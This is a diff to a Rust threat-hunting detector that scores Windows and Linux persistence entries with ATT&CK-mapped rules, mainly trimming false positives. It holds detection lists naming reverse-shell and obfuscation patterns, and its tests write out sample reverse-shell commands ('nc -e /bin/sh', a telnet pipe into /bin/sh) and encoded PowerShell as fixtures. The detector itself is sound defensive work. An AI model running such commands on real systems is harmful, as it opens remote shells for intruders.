@@ -113,7 +113,6 @@ struct PowerShell {
     hidden: bool,
     bypass: bool,
     encoded: bool,
-    quiet: bool,
 }
 
 fn powershell(cmd: &str) -> Option<PowerShell> {
@@ -133,9 +132,6 @@ fn powershell(cmd: &str) -> Option<PowerShell> {
         }
         if (name == "e" || name == "ec" || short_for("encodedcommand", 2)) && next.len() >= 16 && next.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'=')) {
             ps.encoded = true;
-        }
-        if short_for("noprofile", 3) || short_for("noninteractive", 4) || name == "sta" {
-            ps.quiet = true;
         }
     }
     Some(ps)
@@ -177,6 +173,12 @@ fn fetched_is_kept_or_run(cmd: &str) -> bool {
 fn forced_command(raw: &str) -> Option<&str> {
     let rest = raw.split_once("command=\"")?.1;
     Some(rest.split_once('"').map(|x| x.0).unwrap_or(rest))
+}
+
+/// A BITS job that only downloads: its row carries the address of the file, and
+/// the names a content network gives its files are hashes.
+fn bits_download(row: &Row) -> bool {
+    row.technique == "bits_job" && ["http://", "https://", "ftp://"].iter().any(|p| row.command_lower.trim_start().starts_with(p))
 }
 
 fn is_browser_technique(row: &Row) -> bool {
@@ -270,7 +272,7 @@ const RARE_SLOTS: &[&str] = &[
 /// row take the heaviest of them, where rules that read different facts add.
 /// (Summing is what independent evidence does in log space; these are not
 /// independent, each of them is true because the folder is what it is.)
-pub const READS_THE_FOLDER: &[&str] = &["H1008", "H1009", "H1013", "H1015", "H1020", "H2013", "H2020", "H2023", "H3001", "H3002", "H3003", "H3015"];
+pub const READS_THE_FOLDER: &[&str] = &["H1008", "H1009", "H1013", "H1015", "H1020", "H1027", "H2013", "H2020", "H2023", "H3001", "H3002", "H3003", "H3015"];
 
 /// What the rules that fired on a row add to its score: every rule its own
 /// points, and the rules of [`READS_THE_FOLDER`] the heaviest of theirs once.
@@ -335,6 +337,10 @@ const LINUX_MALWARE_NAMES: &[&str] = &[
     "adore-ng", "kovid", "brokepkg", "nuk3gh0st", "bdvl", "azazel", "jynx2", "symbiote", "kaiten", "tsunami", "mirai", "dota3", "kswapd00",
 ];
 
+/// Programs whose own name is one letter away from a system binary's:
+/// `OSPPSVC.EXE` is Office's Software Protection Platform, beside Windows' `sppsvc.exe`.
+const NEAR_NAMES_OF_REAL_PROGRAMS: &[&str] = &["osppsvc"];
+
 /// One letter away: a letter more, a letter less, another letter, or two swapped.
 fn one_letter_away(a: &str, b: &str) -> bool {
     let (a, b) = (a.as_bytes(), b.as_bytes());
@@ -350,6 +356,11 @@ fn one_letter_away(a: &str, b: &str) -> bool {
 /// The COM servers and shell extensions common software registers for one
 /// user, in that user's own folders: where they are is not what is odd in them.
 fn per_user_vendor_com(r: &Row) -> bool {
+    // (a program installed for one user, in the folder Windows gives such installs, registered as the
+    // server of its own class: how a desktop program answers a click on its notification)
+    if r.technique == "com_object_hijacking" && r.image_ext == ".exe" && r.family == DirFamily::UserLocalAppData && r.image.to_lowercase().contains("\\appdata\\local\\programs\\") {
+        return true;
+    }
     matches!(r.technique.as_str(), "com_object_hijacking" | "shell_extension___bho" | "com_treatas_redirect")
         && matches!(r.family, DirFamily::UserLocalAppData | DirFamily::UserAppData)
         && any(
@@ -435,22 +446,46 @@ const DOWNLOAD_EXECUTE: &[&str] = &[
 ];
 
 const REVERSE_SHELL: &[&str] = &[
-    "nc -e", "nc.exe -e", "ncat -e", "nc -c", "ncat -c", "nc64 -e", "/dev/tcp/", "/dev/udp/", "bash -i >&", "bash -i >& ", "sh -i >&", "mkfifo",
+    "/dev/tcp/", "/dev/udp/", "bash -i >&", "bash -i >& ", "sh -i >&", "mkfifo",
     "exec:sh", "exec:bash", "exec:'sh", "exec:\"sh", "exec:'bash", "pty.spawn", "import socket", "import pty", "use socket", "0<&196",
-    "telnet ", "sockets.tcpclient", "new-object net.sockets", "tcpclient(", "system.net.sockets", "socket.socket(", "io.socket", "ruby -rsocket",
-    "php -r '$sock", "fsockopen", "node -e \"require('net')", "require('child_process')", "-l -p ", "-lvp", "-nlvp", "-lvnp", "zsh -c 'zmodload zsh/net/tcp",
+    "sockets.tcpclient", "new-object net.sockets", "tcpclient(", "system.net.sockets", "socket.socket(", "io.socket", "ruby -rsocket",
+    "php -r '$sock", "fsockopen", "node -e \"require('net')", "require('child_process')", "-lvp", "-nlvp", "-lvnp", "zsh -c 'zmodload zsh/net/tcp",
     "ztcp ", "lua -e \"require('socket')", "awk 'begin {s = \"/inet/tcp", "openssl s_client -quiet -connect", "socat tcp", "socat openssl",
     "powershell -nop -c \"$client", "$client = new-object", "$stream = $client",
 ];
 
 const OBFUSCATION: &[&str] = &[
     "base64 -d", "base64 --decode", "base64 -di", "| base64", "|base64", "xxd -r", "xxd -p -r", "openssl enc -d", "openssl base64 -d",
-    "eval \"$(", "eval $(", "eval `", "eval(", "| sh -", "printf '\\x", "$'\\x", "frombase64string", "-encodedcommand", "-enc ",
-    "-e aaa", "-e jab", "-e sqb", "-e iab", "-e caa", "-e dqb", "-enco", "::decompress", "gzipstream", "deflatestream", "[char]",
-    "-join", "replace('", "-replace", "iex(", "invoke-expression", "[scriptblock]::create", "^p^o^w^e", "p^o^w", "c^m^d", "\"^\"", "\\x3", "chr(", "strreverse",
+    "eval \"$(", "eval $(", "eval `", "eval(", "| sh -", "printf '\\x", "$'\\x", "frombase64string", " -encodedcommand", " -enc ",
+    "-e aaa", "-e jab", "-e sqb", "-e iab", "-e caa", "-e dqb", " -enco", "::decompress", "gzipstream", "deflatestream",
+    "iex(", "invoke-expression", "[scriptblock]::create", "^p^o^w^e", "p^o^w", "c^m^d", "\"^\"", "\\x3", "chr(", "strreverse",
     "unescape(", "string.fromcharcode", "rot13", "tr 'a-za-z' 'n-za-mn-za-m'", "rev |", "| rev", "python -c \"exec(", "python3 -c \"exec(",
     "python -c 'exec(", "python3 -c 'exec(", "exec(base64", "exec(__import__('base64')", "exec(__import__(\"base64\")", "perl -e 'use mime::base64", "perl -mmime::base64",
 ];
+
+/// What is obfuscation in a script and an ordinary word elsewhere: `consul
+/// agent -retry-join 10.0.0.5` joins a cluster, `--replace` replaces a file.
+const SCRIPT_OBFUSCATION: &[&str] = &["[char]", "-join", "replace('", "-replace"];
+
+/// The command is PowerShell's or a script host's, or the row is a line of a PowerShell profile.
+fn in_a_script_host(r: &Row) -> bool {
+    powershell(&r.command_lower).is_some() || r.technique.contains("powershell") || any(&r.command_lower, &["mshta", "wscript", "cscript", "javascript:", "vbscript:"])
+}
+
+/// netcat told to run a program (`-e`, `-c`) or to listen on a port (`-l -p`),
+/// or telnet given somewhere to go: the tool read as a word of the command, so
+/// `rsync -e ssh`, `sync -c` and `ls -l -p` are not it.
+fn netcat_or_telnet_shell(cmd: &str) -> bool {
+    let words: Vec<&str> = cmd.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | '|' | ';' | '&' | '(' | ')')).filter(|w| !w.is_empty()).collect();
+    words.iter().enumerate().any(|(i, word)| {
+        let rest = &words[i + 1..];
+        match stem(word.rsplit(['\\', '/']).next().unwrap_or(word)) {
+            "nc" | "ncat" | "netcat" | "nc64" => rest.iter().any(|a| matches!(*a, "-e" | "-c" | "--exec" | "--sh-exec")) || (rest.contains(&"-l") && rest.contains(&"-p")),
+            "telnet" => !rest.is_empty(),
+            _ => false,
+        }
+    })
+}
 
 const DEFENCE_TAMPERING: &[&str] = &[
     "set-mppreference", "add-mppreference", "disablerealtimemonitoring", "disableioavprotection", "disablebehaviormonitoring", "exclusionpath",
@@ -555,8 +590,8 @@ pub static RULES: &[Rule] = &[
                 && powershell(&r.command_lower).is_some()
                 && (any(
                     &plain(&r.command_lower),
-                    &["-w hidden", "-w h ", "-win hidden", "-windowstyle hidden", "-windowstyle h", "-ep bypass", "-exec bypass", "-executionpolicy bypass", "-ep unrestricted", "-nop ", "-noprofile", "-noni", "-noninteractive", "-sta "],
-                ) || powershell(&r.command_lower).is_some_and(|ps| ps.hidden || ps.bypass || ps.quiet))
+                    &["-w hidden", "-w h ", "-win hidden", "-windowstyle hidden", "-windowstyle h", "-ep bypass", "-exec bypass", "-executionpolicy bypass", "-ep unrestricted"],
+                ) || powershell(&r.command_lower).is_some_and(|ps| ps.hidden || ps.bypass))
         },
     },
     Rule {
@@ -643,7 +678,7 @@ pub static RULES: &[Rule] = &[
         attack: "T1059",
         level: Level::High,
         title: "Script run from a user-writable folder",
-        check: |r| is_windows(r) && WINDOWS_SCRIPT_EXT.contains(&r.image_ext.as_str()) && (r.family.is_user_writable() || r.family == DirFamily::Other || r.family == DirFamily::DriveRoot),
+        check: |r| is_windows(r) && WINDOWS_SCRIPT_EXT.contains(&r.image_ext.as_str()) && r.family.is_user_writable(),
     },
     Rule {
         id: "H1010",
@@ -1000,7 +1035,7 @@ pub static RULES: &[Rule] = &[
         attack: "T1059",
         level: Level::High,
         title: "Reverse shell",
-        check: |r| !is_browser_technique(r) && any(&r.command_lower, REVERSE_SHELL),
+        check: |r| !is_browser_technique(r) && (any(&r.command_lower, REVERSE_SHELL) || netcat_or_telnet_shell(&r.command_lower)),
     },
     Rule {
         id: "H3006",
@@ -1010,6 +1045,7 @@ pub static RULES: &[Rule] = &[
         check: |r| {
             !is_browser_technique(r)
                 && (any(&r.command_lower, OBFUSCATION)
+                    || (any(&r.command_lower, SCRIPT_OBFUSCATION) && in_a_script_host(r))
                     // (`-ec` is PowerShell's encoded command; of `sh -ec` it is "stop at the first error")
                     || (r.os != Os::Linux && r.command_lower.contains("-ec "))
                     || tokens(&r.command_lower).any(|t| t == "iex")
@@ -1070,7 +1106,7 @@ pub static RULES: &[Rule] = &[
         level: Level::Low,
         title: "Random-looking or tiny file name",
         // (the tools of a Linux system have names of two letters, `sh`, `ip`, `rc`: in its own folders a tiny name says nothing)
-        check: |r| runs_code(r) && matches!(r.name_class, NameClass::HexLike | NameClass::DigitHeavy | NameClass::Tiny) && r.family != DirFamily::Bare && !(is_linux(r) && r.name_class == NameClass::Tiny && (r.family.is_system() || r.family == DirFamily::Etc)),
+        check: |r| runs_code(r) && matches!(r.name_class, NameClass::HexLike | NameClass::DigitHeavy | NameClass::Tiny) && r.family != DirFamily::Bare && !bits_download(r) && !(is_linux(r) && r.name_class == NameClass::Tiny && (r.family.is_system() || r.family == DirFamily::Etc)),
     },
     Rule {
         id: "H3014",
@@ -1093,6 +1129,15 @@ pub static RULES: &[Rule] = &[
 /// `tests/test_hunt_corpus.rs`): kept apart so the catalogue above reads as it did.
 static LATER: &[Rule] = &[
     Rule {
+        id: "H1027",
+        attack: "T1059",
+        level: Level::Medium,
+        title: "Script run from a folder no program is installed in",
+        // (`D:\jobs\backup.ps1`, `C:\Scripts\sync.cmd`: where administrators keep their own, and where
+        // somebody else's can be left. A folder users write to is `H1009`.)
+        check: |r| is_windows(r) && WINDOWS_SCRIPT_EXT.contains(&r.image_ext.as_str()) && matches!(r.family, DirFamily::Other | DirFamily::DriveRoot),
+    },
+    Rule {
         id: "H1020",
         attack: "T1218",
         level: Level::High,
@@ -1107,7 +1152,7 @@ static LATER: &[Rule] = &[
         check: |r| {
             let name = stem(&r.image_name);
             // (programs only: among the libraries of Windows there are such pairs, `iertutil.dll` and `certutil`)
-            is_windows(r) && name.len() >= 5 && name != "service" && r.image_ext == ".exe" && !SYSTEM_BINARY_NAMES.contains(&r.image_name.as_str()) && SYSTEM_BINARY_NAMES.iter().any(|known| stem(known).len() >= 5 && one_letter_away(name, stem(known)))
+            is_windows(r) && name.len() >= 5 && name != "service" && !NEAR_NAMES_OF_REAL_PROGRAMS.contains(&name) && r.image_ext == ".exe" && !SYSTEM_BINARY_NAMES.contains(&r.image_name.as_str()) && SYSTEM_BINARY_NAMES.iter().any(|known| stem(known).len() >= 5 && one_letter_away(name, stem(known)))
         },
     },
     Rule {
@@ -1209,6 +1254,8 @@ static LATER: &[Rule] = &[
                 && r.image_ext != ".sys"
                 && !r.image.to_lowercase().contains("\\drivers\\")
                 && !r.image.to_lowercase().contains("\\driverstore\\")
+                // (the icons of installed products, which Windows Installer keeps under its own folder)
+                && !r.image.to_lowercase().contains("\\windows\\installer\\")
                 && super::known_good::name_windows_does_not_ship(r)
         },
     },
@@ -1325,6 +1372,76 @@ mod tests {
             ..Default::default()
         };
         normalize(0, &e)
+    }
+
+    #[test]
+    fn a_tool_or_a_parameter_is_read_as_a_word_and_not_inside_another() {
+        const CRON: &str = "linux:cron:user_spool";
+        const RUN: &str = "windows:persistence:registry_run_key";
+        // rsync over ssh, a sync by checksum and a listing are not netcat
+        for cmd in ["User Cron 0 3 * * *: rsync -e ssh /srv/data backup@10.0.0.5:/data", "User Cron 0 3 * * *: rsync -c /srv/a /srv/b", "User Cron 0 3 * * *: ls -l -p /srv > /var/log/listing"] {
+            assert!(!ids(CRON, cmd).contains(&"H3005"), "{cmd}");
+        }
+        for cmd in ["User Cron * * * * *: nc -e /bin/sh 10.0.0.5 4444", "User Cron * * * * *: /usr/bin/ncat 10.0.0.5 4444 -e /bin/bash", "User Cron @reboot: nc -l -p 4444", "User Cron * * * * *: telnet 10.0.0.5 4444 | /bin/sh | telnet 10.0.0.5 4445"] {
+            assert!(ids(CRON, cmd).contains(&"H3005"), "{cmd}");
+        }
+        assert!(ids(RUN, r"C:\ProgramData\nc.exe -e cmd.exe 10.0.0.5 4444").contains(&"H3005"));
+        // the launcher of a packaged program names a protocol, not PowerShell's encoded command
+        assert!(!ids(RUN, r#"C:\Program Files\Vendor\App\App.Launcher.exe "----ms-protocol:ms-encodedlaunch:App?ContractId=Windows.StartupTask&TaskId=App""#).contains(&"H3006"));
+        for cmd in ["powershell -encodedcommand SQBFAFgAIAAoAE4AZQB3AC0A", "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0A", "cmd /c powershell -e SQBFAFgAIAAoAE4AZQB3AC0A"] {
+            assert!(ids(RUN, cmd).contains(&"H3006"), "{cmd}");
+        }
+        // joining a cluster and replacing a file are not obfuscation; in PowerShell they are how a word is hidden
+        assert!(!ids("windows:persistence:windows_service", r#""C:\Program Files\Consul\consul.exe" agent -retry-join 10.0.0.5"#).contains(&"H3006"));
+        assert!(!ids("linux:systemd:service", "/usr/bin/consul agent -retry-join 10.0.0.5 -config-dir=/etc/consul.d").contains(&"H3006"));
+        assert!(ids(RUN, "powershell -c \"&(('i','e','x') -join '') $x\"").contains(&"H3006"));
+        assert!(ids(RUN, "powershell -c \"$a='IxEX' -replace 'x',''; & $a $b\"").contains(&"H3006"));
+    }
+
+    #[test]
+    fn powershell_without_a_profile_is_not_hidden_nor_a_bypass() {
+        const TASK: &str = "windows:persistence:scheduled_task";
+        assert!(!ids(TASK, r"powershell.exe -NoProfile -File C:\Program Files\Vendor\job.ps1").contains(&"H1002"));
+        assert!(!ids(TASK, r"powershell.exe -NoProfile -NonInteractive -File C:\Program Files\Vendor\job.ps1").contains(&"H1002"));
+        assert!(ids(TASK, r"powershell.exe -NoProfile -WindowStyle Hidden -File C:\Program Files\Vendor\job.ps1").contains(&"H1002"));
+        assert!(ids(TASK, r"powershell.exe -nop -ep bypass -File C:\Program Files\Vendor\job.ps1").contains(&"H1002"));
+    }
+
+    #[test]
+    fn a_script_is_graded_by_the_folder_it_runs_from() {
+        const TASK: &str = "windows:persistence:scheduled_task";
+        // a folder users write to: high
+        let user = ids(TASK, r"powershell.exe -File C:\Users\bob\AppData\Roaming\upd.ps1");
+        assert!(user.contains(&"H1009") && !user.contains(&"H1027"), "{user:?}");
+        assert_eq!(by_id("H1009").unwrap().level, Level::High);
+        // a folder of somebody's own, or the root of a drive: medium
+        for cmd in [r"powershell.exe -File D:\jobs\backup.ps1", r"C:\Scripts\sync.cmd", r"wscript.exe C:\run.vbs"] {
+            let i = ids(TASK, cmd);
+            assert!(i.contains(&"H1027") && !i.contains(&"H1009"), "{cmd}: {i:?}");
+        }
+        assert_eq!(by_id("H1027").unwrap().level, Level::Medium);
+        // installed with a program: neither
+        let installed = ids(TASK, r"wscript.exe C:\Program Files\Vendor\run.vbs");
+        assert!(!installed.contains(&"H1009") && !installed.contains(&"H1027"), "{installed:?}");
+        // the two read one fact, the folder: they are counted once
+        assert!(READS_THE_FOLDER.contains(&"H1027"));
+    }
+
+    #[test]
+    fn names_and_places_of_real_software_are_not_taken_for_a_disguise() {
+        // Office's licensing service, one letter away from Windows' own
+        assert!(!ids("windows:persistence:windows_service", r#""C:\Program Files\Common Files\Microsoft Shared\OfficeSoftwareProtectionPlatform\OSPPSVC.EXE""#).contains(&"H1021"));
+        assert!(ids("windows:persistence:windows_service", r"C:\ProgramData\svch0st.exe").contains(&"H1021"));
+        // the file a BITS job downloads has the name its server gave it
+        assert!(!ids("windows:persistence:bits_job", "http://edgedl.example.net/edgedl/diffgen/1f8a9c0b7d6e5f4a3b2c1d0e9f8a7b6c").contains(&"H3013"));
+        assert!(ids("windows:persistence:bits_job", r"C:\ProgramData\1f8a9c0b7d6e5f4a.exe").contains(&"H3013"), "what a job runs when it ends is still read");
+        // a program installed for one user that serves its own class
+        let own = ids("windows:persistence:com_object_hijacking", r#""C:\Users\bob\AppData\Local\Programs\Vendor\Drive\Drive.exe" -ToastActivated"#);
+        assert!(!own.contains(&"H1008") && own.contains(&"H3002"), "{own:?}");
+        assert!(ids("windows:persistence:com_object_hijacking", r"C:\Users\bob\AppData\Roaming\x\payload.dll").contains(&"H1008"), "a library in a profile is still said");
+        // the icons Windows Installer keeps of a product
+        assert!(!ids("windows:persistence:registry_run_key", r"C:\Windows\Installer\{90160000-000F-0000-1000-0000000FF1CE}\vendorapp.exe").contains(&"H1026"));
+        assert!(ids("windows:persistence:windows_service", r"C:\Windows\System32\coreupdater.exe").contains(&"H1026"));
     }
 
     fn ids(artifact: &str, cmd: &str) -> Vec<&'static str> {
